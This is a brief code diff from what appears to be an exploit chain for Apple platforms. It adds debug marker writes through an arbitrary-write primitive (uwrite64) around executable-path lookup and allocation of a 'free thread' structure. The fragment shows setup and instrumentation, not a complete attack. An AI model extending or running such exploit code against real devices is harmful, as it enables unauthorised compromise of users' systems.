@@ -653,7 +653,9 @@
     if (executable_name == 0n) {
       let length = BigInt("0x1024");
       let executable_path = calloc(1n, length);
+      uwrite64(_marker_surface + 0x3F08n, 0x5049303300000000n); // "PI03\0\0\0\0"
       _NSGetExecutablePath(executable_path, get_bigint_addr(length));
+      uwrite64(_marker_surface + 0x3F08n, 0x5049303400000000n); // "PI04\0\0\0\0"
       executable_name = strrchr(executable_path, 0x2fn);
       if (executable_name != 0n) {
         executable_name = executable_name + 0x1n;
@@ -662,6 +664,7 @@
       }
     }
     free_thread_arg = calloc(1n, PAGE_SIZE);
+    uwrite64(_marker_surface + 0x3F08n, 0x5049303500000000n); // "PI05\0\0\0\0"
     LOG("[+] free_thread_arg: " + free_thread_arg.hex());
     free_thread_start_ptr = free_thread_arg;
     free_target_sync_ptr = free_thread_arg + 0x8n;
